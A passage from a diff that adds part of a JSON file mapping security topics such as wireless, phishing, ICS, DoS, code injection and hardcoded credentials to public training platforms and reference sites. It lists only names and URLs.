+        "platform": "root-me"
+      }
+    ],
+    "wireless": [
+      {
+        "name": "TryHackMe (wireless rooms via learning paths)",
+        "url": "https://tryhackme.com",
+        "platform": "tryhackme"
+      },
+      {
+        "name": "HackTheBox Academy",
+        "url": "https://academy.hackthebox.com",
+        "platform": "hackthebox-academy"
+      }
+    ],
+    "email": [
+      {
+        "name": "LetsDefend SOC Analyst path (phishing)",
+        "url": "https://letsdefend.io/path/soc-analyst-learning-path",
+        "platform": "letsdefend"
+      },
+      {
+        "name": "Blue Team Labs Online (phishing investigations)",
+        "url": "https://blueteamlabs.online/home/challenges",
+        "platform": "btlo"
+      }
+    ],
+    "ics-scada": [
+      {
+        "name": "MITRE ATT&CK for ICS",
+        "url": "https://attack.mitre.org/matrices/ics/",
+        "platform": "mitre-attack"
+      }
+    ],
+    "dos": [
+      {
+        "name": "Vulhub (DoS-related CVE environments)",
+        "url": "https://github.com/vulhub/vulhub",
+        "platform": "vulhub"
+      }
+    ],
+    "code-injection": [
+      {
+        "name": "PentesterLab exercises",
+        "url": "https://pentesterlab.com/exercises",
+        "platform": "pentesterlab"
+      },
+      {
+        "name": "PayloadsAllTheThings",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "hardcoded-creds": [
+      {
+        "name": "gitleaks / TruffleHog scanning targets",
+        "url": "https://github.com/gitleaks/gitleaks",
+        "platform": "vulhub"
+      },
+      {
+        "name": "Root-Me (credential leakage challenges)",
+        "url": "https://www.root-me.org/en/Challenges/Web-Server/",
+        "platform": "root-me"
+      }
+    ]
+  }
+}
